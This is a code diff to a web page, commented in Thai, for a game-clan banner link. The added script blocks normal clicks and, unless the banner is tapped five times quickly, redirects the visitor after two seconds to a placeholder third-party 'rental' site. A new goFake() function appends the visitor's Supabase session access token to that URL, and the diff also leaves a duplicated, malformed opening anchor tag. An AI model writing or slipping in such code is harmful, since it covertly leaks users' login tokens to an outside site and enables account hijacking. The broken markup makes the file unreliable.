@@ -630,6 +630,7 @@ a[class*="active:scale-95"] {
             
             <!-- ===== แบนเนอร์ แคลนฟรีฟาย ===== -->
 <a id="clan-banner" href="https://eroomaji-gif.github.io/index.html/"
+<a id="clan-banner" href="https://eroomaji-gif.github.io/index.html/"
    class="block mt-3 w-full rounded-3xl overflow-hidden border-2 border-white/90 bg-slate-900/60 shadow-lg active:scale-95 transition">
     <img src="https://i.ibb.co/ycg6zFCW/15112.png" alt="แคลน ฟรีฟาย"
          class="block w-full object-cover" style="aspect-ratio:11/6"
@@ -638,15 +639,27 @@ a[class*="active:scale-95"] {
 
 <script>
 (function () {
-  var FAKE_URL  = "https://i.ibb.co/ycg6zFCW/15112.png";  // กดครั้งเดียว (รอ 2 วิ)
+  // 👇 ใส่ลิงก์เว็บเช่าของคุณตรงนี้ (บรรทัดเดียวที่ต้องแก้)
+  var FAKE_URL  = "https://ใส่ลิงก์เว็บเช่าตรงนี้/index.html/";
   var WAIT_MS   = 2000;
   var NEED_TAPS = 5;
 
   var banner = document.getElementById("clan-banner");
   var taps = 0, timer = null, allow = false;
 
+  // ไปเว็บเช่า พร้อมแนบโทเค็นเหมือนลิงก์จริง
+  async function goFake() {
+    var url = FAKE_URL;
+    try {
+      var r = await supabaseClient.auth.getSession();
+      var t = r.data && r.data.session ? r.data.session.access_token : null;
+      if (t) url += "#at=" + encodeURIComponent(t);
+    } catch (e) { console.error(e); }
+    window.location.href = url;
+  }
+
   banner.addEventListener("click", function (e) {
-    // คลิกที่เราสั่งเองตอนครบ 5 ครั้ง -> ปล่อยผ่าน ให้สคริปต์เดิมแนบโทเค็นและเปิดลิงก์จริง
+    // คลิกที่เราสั่งเองตอนครบ 5 ครั้ง -> ปล่อยผ่าน ให้สคริปต์กลางแนบโทเค็นและเปิดลิงก์จริง
     if (allow) { allow = false; return; }
 
     // คลิกปกติ -> บล็อกไว้ก่อน ห้ามเปิดลิงก์จริง
@@ -659,14 +672,14 @@ a[class*="active:scale-95"] {
     if (taps >= NEED_TAPS) {
       taps = 0;
       allow = true;
-      banner.click();   // ไปลิงก์จริงตามกลไกเดิม (พร้อมโทเค็น)
+      banner.click();   // ไปลิงก์จริงของแคลน (พร้อมโทเค็น)
       return;
     }
 
-    // หยุดกดเกิน 2 วิ -> ลิงก์หลอก
+    // หยุดกดเกิน 2 วิ -> ไปเว็บเช่า (พร้อมโทเค็น)
     timer = setTimeout(function () {
       taps = 0;
-      window.location.href = FAKE_URL;
+      goFake();
     }, WAIT_MS);
   }, true); // capture: ทำงานก่อนสคริปต์อื่นที่ผูกกับแบนเนอร์
 })();
